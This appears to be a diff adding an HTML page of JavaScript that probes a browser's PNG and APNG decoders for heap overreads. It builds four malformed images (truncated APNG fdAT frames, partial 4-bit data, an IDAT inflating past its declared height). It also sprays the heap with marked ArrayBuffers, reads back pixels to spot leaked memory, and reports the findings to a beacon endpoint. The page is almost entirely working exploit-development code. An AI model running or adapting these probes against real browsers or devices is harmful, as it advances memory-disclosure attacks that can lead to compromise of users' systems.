@@ -1,0 +1,181 @@
+<!DOCTYPE html>
+<html>
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>F4P image overread vectors — APNG fdAT / interlaced / low bitdepth</title>
+</head>
+<body style="margin:0;background:#000">
+<pre id="out" style="position:fixed;inset:0;overflow:auto;margin:0;padding:8px;box-sizing:border-box;background:#000;color:#0f0;font:12px monospace;white-space:pre-wrap">F4P: image overread vectors → raw heap bytes as pixels (14.20 Pro)</pre>
+<script>
+'use strict';
+/*
+  F4P: which image decoder path overreads past truncated pixel data on
+  14.20 Pro? f4o showed plain PNG zero-fills short rows. Try:
+    A) APNG fdAT frame, inflated to 2 rows, 256x256 frame.
+    B) APNG: IDAT default image (2 rows) + fdAT frame 1 (2 rows), acTL=2.
+    C) 4-bit grayscale PNG, IDAT inflated to partial rows.
+    D) PNG 256x256, IDAT inflates to 300 rows (MORE than declared) ->
+       decoder reads past output buffer.
+  Each: load, drawImage, getImageData, report row2 hex + nonzero count in
+  rows 2+ (heap overread) vs zeros.
+*/
+var O = document.getElementById('out');
+function say(s) { O.textContent += '\n' + s; }
+var _imgs = []; for (var i = 0; i < 40; i++) _imgs.push(new Image());
+var _ix = 0;
+function bk(tag, d) {
+  var img = _imgs[_ix++] || (new Image());
+  img.src = '/beacon/F4P-' + tag + '?d=' + encodeURIComponent(String(d).slice(0, 800)) + '&t=' + Date.now();
+}
+bk('BOOT', navigator.userAgent.slice(0, 80));
+
+var crcTable = (function() {
+  var t = [];
+  for (var n = 0; n < 256; n++) { var c = n; for (var k = 0; k < 8; k++) c = (c & 1) ? (0xEDB88320 ^ (c >>> 1)) : (c >>> 1); t[n] = c >>> 0; }
+  return t;
+})();
+function crc32(buf) { var c = 0xFFFFFFFF; for (var i = 0; i < buf.length; i++) c = crcTable[(c ^ buf[i]) & 0xFF] ^ (c >>> 8); return (c ^ 0xFFFFFFFF) >>> 0; }
+function adler32(buf) { var a = 1, b = 0; for (var i = 0; i < buf.length; i++) { a = (a + buf[i]) % 65521; b = (b + a) % 65521; } return ((b << 16) | a) >>> 0; }
+function u32be(v) { return [(v >> 24) & 0xFF, (v >> 16) & 0xFF, (v >> 8) & 0xFF, v & 0xFF]; }
+function u16le(v) { return [v & 0xFF, (v >> 8) & 0xFF]; }
+function pngChunk(type, data) {
+  var t = []; for (var i = 0; i < 4; i++) t.push(type.charCodeAt(i));
+  var crcInput = t.concat(data);
+  return u32be(data.length).concat(t, data, u32be(crc32(crcInput)));
+}
+function zlibStored(raw) {
+  var out = [0x78, 0x01];
+  var n = raw.length;
+  out.push(0x01);
+  out = out.concat(u16le(n), u16le((~n) & 0xFFFF));
+  for (var i = 0; i < n; i++) out.push(raw[i]);
+  return out.concat(u32be(adler32(raw)));
+}
+function sig() { return [0x89, 0x50, 0x4E, 0x47, 0x0D, 0x0A, 0x1A, 0x0A]; }
+function toDataUri(bytes) { var bin = ''; for (var i = 0; i < bytes.length; i++) bin += String.fromCharCode(bytes[i]); return 'data:image/png;base64,' + btoa(bin); }
+
+var W = 256, H = 256, ROW = 1 + W * 4;
+function rowBytes(fill) {
+  var r = [0x00];
+  for (var x = 0; x < W; x++) r.push(fill[0], fill[1], fill[2], fill[3]);
+  return r;
+}
+function twoRows(f1, f2) { return rowBytes(f1).concat(rowBytes(f2)); }
+
+function nonzeroRows2plus(data) {
+  var nz = 0, first = [];
+  for (var r = 2; r < H; r++) {
+    for (var x = 0; x < W; x++) {
+      var i = (r * W + x) * 4;
+      if (data[i] || data[i+1] || data[i+2] || data[i+3]) {
+        nz++;
+        if (first.length < 12) first.push('r' + r + 'x' + x + '=' + data[i].toString(16).padStart(2,'0') + data[i+1].toString(16).padStart(2,'0') + data[i+2].toString(16).padStart(2,'0') + data[i+3].toString(16).padStart(2,'0'));
+      }
+    }
+  }
+  return { nz: nz, first: first };
+}
+function rowHex(data, r) {
+  var s = [];
+  for (var x = 0; x < 8; x++) { var i = (r * W + x) * 4; s.push(data[i].toString(16).padStart(2,'0') + data[i+1].toString(16).padStart(2,'0') + data[i+2].toString(16).padStart(2,'0') + data[i+3].toString(16).padStart(2,'0')); }
+  return s.join(' ');
+}
+
+function testImg(label, pngBytes) {
+  bk(label + '-BUILT', pngBytes.length + 'B');
+  var img = new Image();
+  img.onload = function() {
+    bk(label + '-LOAD', img.width + 'x' + img.height);
+    var canvas = document.createElement('canvas');
+    canvas.width = W; canvas.height = H;
+    var ctx = canvas.getContext('2d');
+    ctx.drawImage(img, 0, 0);
+    var data;
+    try { data = ctx.getImageData(0, 0, W, H).data; } catch (e) { bk(label + '-GID-ERR', e.message); return; }
+    bk(label + '-R0R1', rowHex(data, 0) + ' | ' + rowHex(data, 1));
+    bk(label + '-R2', rowHex(data, 2));
+    var res = nonzeroRows2plus(data);
+    bk(label + '-NZ', 'rows2+ nonzero=' + res.nz + '/' + ((H - 2) * W) + ' first: ' + res.first.join(' '));
+  };
+  img.onerror = function() { bk(label + '-ERR', 'decode failed'); };
+  img.src = toDataUri(pngBytes);
+}
+
+/* Heap spray */
+bk('SPRAY', '200 x AB(4096) 0xDEAD');
+var sprays = [];
+for (var i = 0; i < 200; i++) { var ab = new ArrayBuffer(4096); var v = new Uint32Array(ab); for (var j = 0; j < v.length; j++) v[j] = 0xDEAD0000 | (i << 8) | (j & 0xFF); sprays.push(ab); }
+
+var ihdrRGBA = u32be(W).concat(u32be(H), [8, 6, 0, 0, 0]);
+var raw2 = twoRows([0xFF,0,0,0xFF], [0,0xFF,0,0xFF]);
+
+/* A) APNG fdAT single frame, inflated 2 rows */
+(function() {
+  var fdatData = zlibStored(raw2);
+  var fdat = u32be(0).concat(u32be(0), fdatData); /* seq=0 frame=0 */
+  var actl = u32be(1).concat(u32be(0)); /* num_frames=1 num_plays=0 */
+  var png = sig().concat(pngChunk('IHDR', ihdrRGBA), pngChunk('acTL', actl), pngChunk('fdAT', fdat), pngChunk('IEND', []));
+  testImg('A-APNG-fdAT', png);
+})();
+
+/* B) APNG: IDAT default (2 rows) + fdAT frame1 (2 rows), acTL=2 */
+(function() {
+  var idatData = zlibStored(raw2);
+  var fdatData = zlibStored(raw2);
+  var fdat = u32be(1).concat(u32be(1), fdatData); /* seq=1 frame=1 */
+  var actl = u32be(2).concat(u32be(0));
+  var png = sig().concat(pngChunk('IHDR', ihdrRGBA), pngChunk('acTL', actl), pngChunk('IDAT', idatData), pngChunk('fdAT', fdat), pngChunk('IEND', []));
+  testImg('B-APNG-idat-fdat', png);
+})();
+
+/* C) 4-bit grayscale PNG, IDAT partial. IHDR width=256 height=256 bitdepth=4 colortype=0.
+   row = 1 filter + 128 bytes (256 px * 4bit /2). inflate 2 rows = 2*129=258 bytes. */
+(function() {
+  var ihdr4 = u32be(W).concat(u32be(H), [4, 0, 0, 0, 0]);
+  var rpr = 1 + (W / 2); /* 129 */
+  var raw = [];
+  raw.push(0x00); for (var x = 0; x < W/2; x++) raw.push(0xAB); /* row0 */
+  raw.push(0x00); for (var x = 0; x < W/2; x++) raw.push(0xCD); /* row1 */
+  var idat = zlibStored(raw);
+  var png = sig().concat(pngChunk('IHDR', ihdr4), pngChunk('IDAT', idat), pngChunk('IEND', []));
+  bk('C-4BIT-BUILT', png.length + 'B raw=' + raw.length);
+  var img = new Image();
+  img.onload = function() {
+    var canvas = document.createElement('canvas'); canvas.width = W; canvas.height = H;
+    var ctx = canvas.getContext('2d'); ctx.drawImage(img, 0, 0);
+    var data; try { data = ctx.getImageData(0, 0, W, H).data; } catch (e) { bk('C-GID-ERR', e.message); return; }
+    bk('C-R0R1', rowHex(data, 0) + ' | ' + rowHex(data, 1));
+    bk('C-R2', rowHex(data, 2));
+    var res = nonzeroRows2plus(data);
+    bk('C-NZ', 'rows2+ nonzero=' + res.nz + ' first: ' + res.first.join(' '));
+  };
+  img.onerror = function() { bk('C-ERR', 'decode failed'); };
+  img.src = toDataUri(png);
+})();
+
+/* D) PNG 256x256, IDAT inflates to 300 rows (MORE than declared 256).
+   Decoder allocates 256 rows output; inflates 300 rows -> reads/writes past. */
+(function() {
+  var raw = [];
+  for (var r = 0; r < 300; r++) raw = raw.concat(rowBytes([r & 0xFF, (r*7) & 0xFF, (r*13) & 0xFF, 0xFF]));
+  var idat = zlibStored(raw);
+  var png = sig().concat(pngChunk('IHDR', ihdrRGBA), pngChunk('IDAT', idat), pngChunk('IEND', []));
+  bk('D-OVERSIZE-BUILT', png.length + 'B raw=' + raw.length + ' (300 rows vs 256 declared)');
+  var img = new Image();
+  img.onload = function() {
+    var canvas = document.createElement('canvas'); canvas.width = W; canvas.height = H;
+    var ctx = canvas.getContext('2d'); ctx.drawImage(img, 0, 0);
+    var data; try { data = ctx.getImageData(0, 0, W, H).data; } catch (e) { bk('D-GID-ERR', e.message); return; }
+    bk('D-R0R1', rowHex(data, 0) + ' | ' + rowHex(data, 1));
+    bk('D-R255', rowHex(data, 255));
+    var res = nonzeroRows2plus(data);
+    bk('D-NZ', 'rows2+ nonzero=' + res.nz + ' first: ' + res.first.join(' '));
+  };
+  img.onerror = function() { bk('D-ERR', 'decode failed'); };
+  img.src = toDataUri(png);
+})();
+bk('DONE-START', '4 vectors');
+</script>
+</body>
+</html>
